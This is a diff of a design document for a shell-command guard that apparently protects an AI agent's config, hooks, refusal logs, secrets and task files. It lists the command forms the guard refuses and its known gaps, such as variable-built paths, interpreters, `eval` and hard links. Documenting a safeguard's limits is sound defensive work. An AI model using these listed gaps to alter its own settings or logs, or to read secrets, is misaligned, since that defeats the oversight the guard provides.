-- `n=A; n=CLAUDE_CONFIG_DIR; export $n=x`: a variable that the call sets two times.
-- `export n=CLAUDE_CONFIG_DIR; export $n=x`: a variable that a command such as `export` sets.
-- `n=CLAUDE_CONFIG_DIR; echo n; export $n=x`: a variable whose name is in the call one more time without `$`.
-- `n=CLAUDE_CONFIG_DIR; export ${n:-x}=x`: another expansion than `$n` and `${n}`.
 - `unset CLAUDE_CONFIG_DI{Q..S}`: a brace that counts.
 - `Da=CLAUDE_CONFIG_DIR; unset $D{a,b}`: a brace behind the name of a variable (see the
   list of `secret-read`).
@@ -2980,16 +3064,16 @@ that sets a variable changes what the member gets, and so what the guard
 protects.
 
 The guard checks the path of a redirection or `tee` only when it knows the
-path. A path that a variable, a substitution or a brace expansion builds is not
-checked, for each protected file above but the config and the hooks of git (rule B): with `CLAUDE_CONFIG_DIR` set,
-`echo x > "$CLAUDE_CONFIG_DIR/settings.json"` passes. The file tools check each
+path. A path with a part that it does not know, from a variable, a substitution or a brace expansion, is not
+checked, for each protected file above but the config and the hooks of git (rule B). "Calls with a
+variable" says which values it knows. The file tools check each
 path, because their input has the path as text.
 
 The guard checks a relative path in the folder of the shell, and in the folder of
 each `cd` before it in the same subshell or substitution, because a `cd` can fail.
 It reads the folder of a `cd` from the folder of the `cd` before it. So
 `(cd .claude && echo x > settings.json)` is refused in the project root. For a folder
-from a variable, see "Calls with a variable" in "Reads of secrets". The guard skips a
+from a variable, see "Calls with a variable" (above). The guard skips a
 folder that it does not know.
 `TestGuardProtectedFormsAgreeWithBash` compares each kind of file and each way of
 a write with what bash writes.
@@ -3009,9 +3093,8 @@ and `-r`, for example) and checks the same paths as for a redirection:
 A source is only read, so `cp '<state>/refusals-x.log' /tmp/y` passes. This
 holds for a hard link too: `ln <file> <name>` without `-s`, `cp -l` and
 `cp --link` of a protected file pass, and a later write through the new name
-changes the protected file. A destination that a variable builds is not checked, but for
-rule B, and neither is a source that a variable builds when the destination is a folder,
-because its name is not known. A folder that holds a protected file deeper down is not protected
+changes the protected file. A destination that the guard does not know is not checked, but for
+rule B, and neither is a source that it does not know when the destination is a folder. A folder that holds a protected file deeper down is not protected
 (`cp -r <folder> <project root>/`).
 
 **Fail closed.** The command of each generated hook is:
@@ -3068,8 +3151,8 @@ guard never chases them. A form of them that passes is not a defect:
 - A wrapper that is not on the list, such as `ionice`, `flock`, `chrt`,
   `taskset`, `trap` and `watch`.
 - Another interpreter, such as `python -c`, `perl -e` and `node -e`.
-- `eval`, and a command or a path that a variable or an expansion builds, but for a
-  call of the list "Calls with a variable". The
+- `eval`, and a command or a path that a variable or an expansion builds, when the guard does not
+  know the value ("Calls with a variable"). The
   guard refuses `eval`, a program name that a variable builds, and a
   destructive command on a built path, but for a recursive `rm` whose path it
   surely knows. Each refusal stays; a form of the item that passes is not a
@@ -3090,12 +3173,12 @@ limits of the guard:
 - A program that an interpreter runs, such as `python3 -c`, `perl -e` or
   `awk`, a target of `make` and a script of `npm`, and what a program runs by
   itself, such as a git hook or `core.fsmonitor`.
-- For the rule `task-read`: a path from a variable, a substitution or a brace
+- For the rule `task-read`: a path that the guard does not know, from a variable, a substitution or a brace
   expansion (a glob is expanded, which is a ruling of the guard), `$(<file)`,
   and a `cat` that `find -exec` runs. Another command that shows a task file,
   such as `head`, `tail`, `awk` or `grep`, passes by decision (see **Task
   files**).
-- A script file of a shell that a variable builds (`bash "$f"`), and a link to
+- A script file of a shell that the guard does not know (`bash "$f"`), and a link to
   the standard input as a script file. The guard reads the path as written,
   with no link followed.
 - A program outside the lists of **How the guard reads a command** that runs
@@ -3113,7 +3196,7 @@ limits of the guard:
   `export GIT_DIR='<folder>/.git'; git status` the call passes, and
   `GIT_DIR='<folder>/.git' git status` is refused as a variable before git.
 - A redirection, `tee`, or destination of `cp`, `mv`, `ln`, `install` or
-  `truncate` whose path a variable builds, for each protected file but the ones that
+  `truncate` whose path the guard does not know, for each protected file but the ones that
   rule B counts (**Protected files**). The same holds for a relative path after a
   `cd` into a folder that the guard does not know, after a `cd` with no folder, and
   after a second `cd` when the first one fails:
@@ -3150,11 +3233,10 @@ limits of the guard:
 - On a file system that ignores case, a path with another case can name a
   protected file or folder ([backlog](80-development/40-backlog.md)).
 
-A call of the guard used 55 ms of CPU time for a short command, 56 ms for a
-command of 1400 characters and 57 ms for one with braces and globs (100 runs
-each, Linux, Python 3.14, in the form of the settings command). On a busy
-machine (load 86 on 24 CPUs) the median of the short one was 78 ms from start to
-end. Python starts and compiles the script at each call.
+A call of the guard used 50 ms of CPU time for a short command, 52 ms for a
+command of 1400 characters, 47 ms for one with braces and globs, and 52 ms for one with a loop and three
+variables (100 runs each, Linux, Python 3.14, load 16 on 24 CPUs). Python starts and compiles the script at each call.
+The values of the variables add at most 2 seconds to the longest call that passes.
 
 ### 9.2 `launch`
 
